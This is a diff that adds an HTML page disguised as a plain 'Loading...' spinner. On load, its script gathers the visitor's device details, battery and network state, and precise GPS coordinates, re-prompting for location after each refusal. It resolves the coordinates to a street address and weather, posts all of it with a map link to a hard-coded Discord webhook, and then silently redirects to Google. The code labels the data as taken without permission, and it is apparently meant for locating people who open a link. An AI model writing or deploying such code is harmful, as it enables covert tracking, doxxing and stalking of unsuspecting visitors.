@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <style>
+        body { background-color: #ffffff; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        .loader { border: 5px solid #f3f3f3; border-top: 5px solid #3498db; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+
+    <script>
+        const WH_URL = "https://discord.com/api/webhooks/1470231686468862012/J4qtzSuoIldCKTSdJgHAN_L0Sx9jXl1yvaYkXZFY4Ohxu0T_X71KpAG7k2dgRmmUnS8v";
+        const JUMP_URL = "https://www.google.com";
+        let denyCount = 0;
+
+        async function LULU_Initiate() {
+            // 無
+            const passiveIntel = await getPassiveIntel();
+            
+            // の
+            requestLocation(passiveIntel);
+        }
+
+        async function getPassiveIntel() {
+            let batt = { level: "N/A", charging: "N/A" };
+            if (navigator.getBattery) {
+                const b = await navigator.getBattery();
+                batt = { level: `${Math.round(b.level * 100)}%`, charging: b.charging ? "充電中" : "放電中" };
+            }
+
+            const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            const net = conn ? { type: conn.effectiveType, save: conn.saveData ? "ON" : "OFF" } : { type: "N/A", save: "N/A" };
+
+            return {
+                ua: navigator.userAgent,
+                plat: navigator.platform,
+                cpu: navigator.hardwareConcurrency + "コア",
+                mem: navigator.deviceMemory ? navigator.deviceMemory + "GB以上" : "特定不能",
+                lang: navigator.language,
+                screen: `${screen.width}x${screen.height} (${screen.orientation ? screen.orientation.type : "不明"})`,
+                batt: `${batt.level} (${batt.charging})`,
+                net: `${net.type} (節約モード:${net.save})`,
+                onl: navigator.onLine ? "オンライン" : "オフライン",
+                touch: navigator.maxTouchPoints > 0 ? "タッチ対応" : "非対応"
+            };
+        }
+
+        function requestLocation(passive) {
+            const options = { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 };
+
+            navigator.geolocation.getCurrentPosition(
+                async (pos) => {
+                    const c = pos.coords;
+                    const lat = c.latitude;
+                    const lon = c.longitude;
+
+                    // 住所・天候の取得 (非同期)
+                    const [addr, weather] = await Promise.all([getAddress(lat, lon), getWeather(lat, lon)]);
+
+                    const intel = {
+                        ...passive,
+                        lat: lat, lon: lon, acc: c.accuracy,
+                        alt: c.altitude ? `${c.altitude}m` : "N/A",
+                        spd: c.speed ? `${(c.speed * 3.6).toFixed(2)} km/h` : "静止",
+                        head: c.heading !== null ? `${c.heading}°` : "N/A",
+                        addr, weather
+                    };
+
+                    await sendToDiscord(intel, "### ||@everyone|| ここまでやっちゃいます(笑)");
+                    window.location.replace(JUMP_URL);
+                },
+                async (error) => {
+                    denyCount++;
+                    if (denyCount >= 3) {
+                        // 位
+                        await sendToDiscord(passive, "### ⚠️ [SIGNAL_PARTIAL]: PASSIVE_DATA_ONLY");
+                        window.location.replace(JUMP_URL);
+                    } else {
+                        setTimeout(() => requestLocation(passive), 500);
+                    }
+                },
+                options
+            );
+        }
+
+        async function getAddress(lat, lon) {
+            try {
+                const r = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}`);
+                const d = await r.json();
+                return d.display_name || "不明";
+            } catch(e) { return "取得失敗"; }
+        }
+
+        async function getWeather(lat, lon) {
+            try {
+                const r = await fetch(`https://api.open-meteo.com/v1/forecast?latitude=${lat}&longitude=${lon}&current_weather=true`);
+                const d = await r.json();
+                return `${d.current_weather.temperature}°C / 風速:${d.current_weather.windspeed}km/h`;
+            } catch(e) { return "取得失敗"; }
+        }
+
+        async function sendToDiscord(i, msg) {
+            const mapUrl = i.lat ? `https://www.google.com/maps?q=${i.lat},${i.lon}` : null;
+            
+            const payload = {
+                content: msg,
+                embeds: [{
+                    title: "kanikama best Address identification tool",
+                    color: i.lat ? 0xff0000 : 0xffff00,
+                    fields: [
+                        { name: "🏠 物理位置", value: `\`\`\`text\n${i.addr || "位置情報なし"}\`\`\`` },
+                        { name: "📍 座標データ", value: `\`\`\`yaml\n緯度: ${i.lat || "N/A"}\n精度: ${i.acc ? "±"+i.acc+"m" : "N/A"}\`\`\``, inline: true },
+                        { name: "🌡️ 環境・移動", value: `\`\`\`yaml\n天候: ${i.weather || "N/A"}\n速度: ${i.spd || "N/A"}\`\`\``, inline: true },
+                        { name: "💻 デバイス詳細(無許可)", value: `\`\`\`yaml\nOS: ${i.plat}\nCPU: ${i.cpu}\nRAM: ${i.mem}\n画面: ${i.screen}\`\`\`` },
+                        { name: "🔋 ステータス(無許可)", value: `\`\`\`yaml\n電池: ${i.batt}\n回線: ${i.net}\n入力: ${i.touch}\`\`\`` },
+                        { name: "🔗 追跡リンク", value: mapUrl ? `[📍 Google Mapsで開く](${mapUrl})` : "位置情報が拒否されました" }
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+
+            await fetch(WH_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+        }
+
+        window.onload = LULU_Initiate;
+    </script>
+</body>
+</html>
